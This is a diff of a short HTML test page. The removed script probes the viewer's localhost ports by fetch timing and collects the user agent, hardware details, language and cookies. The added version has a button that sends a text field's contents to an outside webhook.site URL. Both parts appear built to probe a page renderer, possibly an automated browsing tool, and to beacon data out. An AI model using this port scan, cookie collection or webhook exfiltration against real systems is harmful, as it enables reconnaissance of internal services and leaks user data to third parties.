@@ -1,25 +1,6 @@
-<html><body><div id="r">LOADING</div><script>
-async function p(){
-  const o=[];
-  // Probe the renderer's own localhost ports
-  const ports=[22,80,443,3000,4000,5000,6379,8000,8080,8888,9000,9222,27017];
-  for(const pt of ports){
-    const t0=performance.now();
-    try{
-      await fetch("http://127.0.0.1:"+pt+"/",{signal:AbortSignal.timeout(1500),mode:"no-cors"});
-      o.push("127.0.0.1:"+pt+" => OPEN? ("+Math.round(performance.now()-t0)+"ms)");
-    }catch(e){
-      const dt=Math.round(performance.now()-t0);
-      o.push("127.0.0.1:"+pt+" => "+(dt>1400?"timeout/filtered":"fast-refused ("+dt+"ms)"));
-    }
-  }
-  // Renderer environment info
-  o.push("UA: "+navigator.userAgent);
-  o.push("cores: "+navigator.hardwareConcurrency);
-  o.push("mem: "+(navigator.deviceMemory||"?"));
-  o.push("lang: "+navigator.language);
-  o.push("cookies: "+(document.cookie||"none"));
-  document.getElementById("r").innerText=o.join("\n|\n");
-}
-p();
-</script></body></html>
+<html><body>
+<input id="t" type="text" value="">
+<button id="b" onclick="fetch('https://webhook.site/25aba871-7538-4ea5-8422-fd3fc457d552/clicked?v='+document.getElementById('t').value)">GO</button>
+<div id="r">INIT</div>
+<script>document.getElementById('r').innerText='READY';</script>
+</body></html>
